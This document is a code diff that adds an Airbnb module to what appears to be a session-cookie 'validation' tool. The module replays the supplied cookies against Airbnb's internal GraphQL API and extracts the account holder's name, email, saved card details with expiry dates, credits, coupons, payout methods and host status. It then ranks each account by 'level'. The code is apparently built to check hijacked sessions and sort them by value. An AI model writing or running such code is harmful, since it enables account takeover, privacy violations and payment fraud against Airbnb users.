@@ -1137,6 +1137,310 @@ export async function tryFastHttpValidation(
         }
       }
     }
+
+    // ── 21. Airbnb ────────────────────────────────────────────────────────────
+    if (site === 'airbnb.com' || site.endsWith('.airbnb.com') || site === 'airbnb') {
+      const userAttrCookie = bundle.cookies.find((c) => c.name === '_user_attributes')?.value
+      let preUserId = ''
+      let preCurrency = 'USD'
+      let preCountry = ''
+      if (userAttrCookie) {
+        try {
+          const decoded = decodeURIComponent(userAttrCookie)
+          const parsed = JSON.parse(decoded)
+          preUserId = String(parsed?.id_str || parsed?.id || '')
+          if (parsed?.curr) preCurrency = String(parsed.curr)
+          if (parsed?.country || parsed?.country_code) {
+            preCountry = String(parsed.country || parsed.country_code).toUpperCase()
+          }
+        } catch {}
+      }
+      if (!preCountry) {
+        const countryCookie = bundle.cookies.find((c) => c.name === 'country')?.value
+        if (countryCookie) preCountry = countryCookie.toUpperCase()
+      }
+
+      const userGlobalId = preUserId ? Buffer.from(`User:${preUserId}`).toString('base64') : ''
+      const quickpayGlobalId = preUserId ? Buffer.from(`ArgoQuickPayConfiguration:${preUserId}`).toString('base64') : ''
+
+      const airbnbHeaders: Record<string, string> = {
+        'Accept': 'application/json',
+        'Accept-Language': 'en-US,en;q=0.9',
+        'Origin': 'https://www.airbnb.com',
+        'Referer': 'https://www.airbnb.com/',
+        'Sec-Fetch-Dest': 'empty',
+        'Sec-Fetch-Mode': 'cors',
+        'Sec-Fetch-Site': 'same-origin',
+        'x-airbnb-api-key': 'd306zoyjsyarp7ifhu67rjxn52tv0t20',
+        'x-airbnb-graphql-platform': 'web',
+        'x-airbnb-graphql-platform-client': 'minimalist-niobe',
+        'x-airbnb-supports-airlock-v2': 'true',
+        'x-csrf-without-token': '1',
+      }
+
+      const airbnbGet = async (opName: string, shaHash: string, variables: Record<string, unknown> = {}) => {
+        const extensions = JSON.stringify({ persistedQuery: { version: 1, sha256Hash: shaHash } })
+        const params = new URLSearchParams({
+          operationName: opName,
+          locale: 'en',
+          currency: preCurrency,
+          extensions,
+        })
+        if (Object.keys(variables).length > 0) {
+          params.set('variables', JSON.stringify(variables))
+        }
+        const url = `https://www.airbnb.com/api/v3/${opName}/${shaHash}?${params.toString()}`
+        return await doFetch(url, airbnbHeaders)
+      }
+
+      // Step 1: Gate check via GetBookingDelegatesQuery
+      const delegatesHash = 'a9143abab50cffec92c761362f75f1bbdc674bbaf79d546a8f172a9b1bb8b938'
+      const { res, text, json, finalUrl } = await airbnbGet('GetBookingDelegatesQuery', delegatesHash)
+
+      if (res.status === 429 || /rate limit/i.test(text)) {
+        return {
+          handled: true,
+          outcome: {
+            status: 'RATE_LIMITED',
+            verdict: 'rate_limited',
+            result: 'Rate limited (HTTP 429) (Fast API)',
+            finalUrl,
+            httpStatus: 429,
+          },
+        }
+      }
+
+      if (isBotChallenge(res.status, text, res.headers)) {
+        return { handled: false, reason: 'challenge' }
+      }
+
+      if (res.status === 401 || (res.status === 403 && !json)) {
+        return {
+          handled: true,
+          outcome: {
+            status: 'INVALID',
+            verdict: 'unauthenticated',
+            result: 'Airbnb session expired (Fast API)',
+            finalUrl,
+            httpStatus: res.status,
+          },
+        }
+      }
+
+      const data = (json?.data as Record<string, unknown>) || {}
+      const viewer = data.viewer as Record<string, unknown> | null
+      if (!viewer) {
+        return {
+          handled: true,
+          outcome: {
+            status: 'INVALID',
+            verdict: 'unauthenticated',
+            result: 'Airbnb session unauthenticated (viewer is null)',
+            finalUrl,
+            httpStatus: 401,
+          },
+        }
+      }
+
+      // Valid session
+      const userObj = ((viewer.user as Record<string, unknown>) || {})
+      const owner = ((userObj.owner as Record<string, unknown>) || {})
+      let firstName = (owner.displayFirstName as string) || ''
+      let fullName = firstName
+      let email = ''
+      let country = preCountry
+      if (!country) {
+        const cCode = (owner.countryCode as string) || (userObj.countryCode as string) || ''
+        if (cCode) country = String(cCode).toUpperCase()
+      }
+
+      let identityVerified = false
+      const delegates = ((data.bookingDelegates as Record<string, unknown>) || {})
+      const eligibility = (delegates.eligibilityRequirements as Array<Record<string, unknown>>) || []
+      for (const req of eligibility) {
+        if (req && req.type === 'IDENTITY_VERIFICATION' && req.status === 'COMPLETE') {
+          identityVerified = true
+        }
+      }
+
+      // Step 2: Personal Info Query
+      try {
+        const pi = await airbnbGet('PersonalInfoQuery', '994faa790de6a4c48a32c985eb13222136276e60cdb3efcf80c487bfc608c281')
+        const piPresentation = ((pi.json?.data as any)?.presentation || (pi.json?.data as any) || {})
+        const accountInfo = piPresentation.accountInfo || piPresentation.personalInfo || {}
+        if (typeof accountInfo === 'object') {
+          const fn = accountInfo.firstName || accountInfo.first_name || ''
+          const ln = accountInfo.lastName || accountInfo.last_name || ''
+          if (fn && !firstName) firstName = fn
+          if (fn || ln) fullName = `${fn} ${ln}`.trim()
+          if (accountInfo.email) email = String(accountInfo.email)
+        }
+      } catch {}
+
+      // Step 3: Payment Methods Bootstrap Data
+      let paymentDescs: string[] = []
+      let paymentCount = 0
+      if (userGlobalId && preUserId) {
+        try {
+          const pm = await airbnbGet(
+            'PaymentMethodsBootstrapData',
+            '62d37f95e17a82aff7cfb871b85814b3b6602966632049694ee7fcfadc513ef9',
+            {
+              userGlobalId,
+              quickPayConfigurationGlobalId: quickpayGlobalId,
+              userIdAsLong: preUserId,
+              currency: preCurrency,
+            },
+          )
+          const userWallet = (pm.json?.data as any)?.user?.userWallet || {}
+          const instruments = Array.isArray(userWallet.instruments) ? userWallet.instruments : []
+          if (instruments.length > 0) {
+            paymentCount = instruments.length
+            for (const inst of instruments.slice(0, 3)) {
+              if (inst && typeof inst === 'object') {
+                const brand = String(inst.brand || inst.paymentMethodType || 'Card').toUpperCase()
+                const last4 = String(inst.last4 || inst.maskedNumber || '')
+                const expM = inst.expirationMonth || inst.exp_month || ''
+                const expY = inst.expirationYear || inst.exp_year || ''
+                const expStr = expM && expY ? ` [${expM}/${expY}]` : ''
+                if (last4) {
+                  paymentDescs.push(`${brand} **** ${last4}${expStr}`)
+                } else {
+                  paymentDescs.push(brand)
+                }
+              }
+            }
+          }
+        } catch {}
+      }
+
+      // Step 4: Gift Credits
+      let creditsDesc = 'No'
+      let creditsTotal = ''
+      let hasCredits = false
+      try {
+        const cb = await airbnbGet('PaymentMethodsCreditBalances', '813e2574f57c572800d633a5a11c2b536ca4f7920286d862190727d886a96af9')
+        const guestWallet = (cb.json?.data as any)?.presentation?.guestWallet || {}
+        const creditBalances = Array.isArray(guestWallet.creditBalancesWithTransactions)
+          ? guestWallet.creditBalancesWithTransactions
+          : []
+        const creditParts: string[] = []
+        for (const cr of creditBalances) {
+          if (cr && typeof cr === 'object') {
+            const totalFmt = String(cr.totalBalanceFormatted || '').trim()
+            const cname = String(cr.creditName || 'Credit')
+            const amtStr = totalFmt.replace(/[$€£₹,\s]/g, '')
+            const amt = parseFloat(amtStr)
+            if (!isNaN(amt) && amt > 0) {
+              creditParts.push(`${cname}: ${totalFmt}`)
+              hasCredits = true
+            } else if (totalFmt && !['$0.00', '0.00', '$0', '₹0.00', '€0.00', '£0.00'].includes(totalFmt)) {
+              creditParts.push(`${cname}: ${totalFmt}`)
+              hasCredits = true
+            }
+          }
+        }
+        if (creditParts.length > 0) {
+          creditsDesc = creditParts.join(' | ')
+          creditsTotal = creditParts[0] || ''
+        }
+      } catch {}
+
+      // Step 5: Coupons
+      let couponsCount = 0
+      if (preUserId) {
+        try {
+          const cp = await airbnbGet('PaymentMethodsCouponBalances', 'ef2992bb0739875914f0d9025e6b0170280ba420899721c395e5fa00c0bf9f9f', { userId: preUserId })
+          const edges = (cp.json?.data as any)?.coupons?.byUserId?.edges
+          if (Array.isArray(edges)) {
+            couponsCount = edges.length
+          }
+        } catch {}
+      }
+
+      // Step 6: Payout Instruments (Host)
+      let payoutDescs: string[] = []
+      let isHost = false
+      try {
+        const po = await airbnbGet('PayoutPreferencesPayoutInstruments', '20c9289d714c6c21a97e3479c07ed391818d8be7b51cea37f75a098e7d803b02')
+        const instruments = (po.json?.data as any)?.presentation?.payoutPreferences?.payoutInstruments
+        if (Array.isArray(instruments) && instruments.length > 0) {
+          isHost = true
+          for (const pi of instruments.slice(0, 2)) {
+            if (pi && typeof pi === 'object') {
+              payoutDescs.push(String(pi.type || pi.payoutMethodType || 'Payout').toUpperCase())
+            }
+          }
+        }
+      } catch {}
+
+      // Step 7: Wishlists
+      let wishlistCount = 0
+      try {
+        const wl = await airbnbGet('WishlistIndexPageQuery', 'b8b421d802c399b55fb6ac1111014807a454184ad38f198365beb7836c018c18', {
+          networkCacheVersion: 1,
+          queryRetryVersion: 0,
+          limit: 1,
+          offset: 0,
+          treatmentFlags: ['wishlist_should_load_service'],
+        })
+        const pres = (wl.json?.data as any)?.presentation
+        const wlList = pres?.wishlists || pres?.wishlistItems
+        if (Array.isArray(wlList)) {
+          wishlistCount = wlList.length
+        } else if (wlList && typeof wlList === 'object') {
+          wishlistCount = Number(wlList.totalCount || wlList.count || 0)
+        }
+      } catch {}
+
+      // Step 8: Prohost Tools Query
+      try {
+        const pr = await airbnbGet('ProhostToolsQuery', '315e19bdb69953dd25db92f179bb7dea8139ba49451e8d428f53dbb3d9a14edc')
+        const user2 = (pr.json?.data as any)?.viewer?.user
+        if (user2?.isPublishedListingOwner) {
+          isHost = true
+        }
+      } catch {}
+
+      // Calculate level: 0=default, 1=has payment, 2=host, 3=superhost
+      let level = 0
+      if (paymentCount > 0) level = 1
+      if (isHost) level = 2
+
+      const username = email ? email.split('@')[0] : (fullName || preUserId || 'airbnb_user')
+
+      return {
+        handled: true,
+        outcome: {
+          status: 'VALID',
+          verdict: 'authenticated',
+          result: `Authenticated as ${fullName || username} [Level ${level}] (Fast API)`,
+          platform: 'airbnb',
+          finalUrl,
+          httpStatus: 200,
+          metadata: cleanMeta({
+            username,
+            name: fullName || firstName || username,
+            email: email || null,
+            userId: preUserId || null,
+            currency: preCurrency,
+            country: country || null,
+            level,
+            payments: paymentDescs.length > 0 ? paymentDescs.join(' | ') : null,
+            paymentCount,
+            hasPayment: paymentCount > 0,
+            credits: hasCredits ? (creditsTotal || creditsDesc) : null,
+            hasCredits,
+            coupons: couponsCount > 0 ? couponsCount : null,
+            payouts: payoutDescs.length > 0 ? payoutDescs.join(' | ') : null,
+            hasPayout: payoutDescs.length > 0,
+            isHost,
+            identityVerified,
+            wishlists: wishlistCount > 0 ? wishlistCount : null,
+          }),
+        },
+      }
+    }
   } catch {
     // Network or timeout during fast API check: fall back to browser
     return { handled: false, reason: 'inconclusive' }
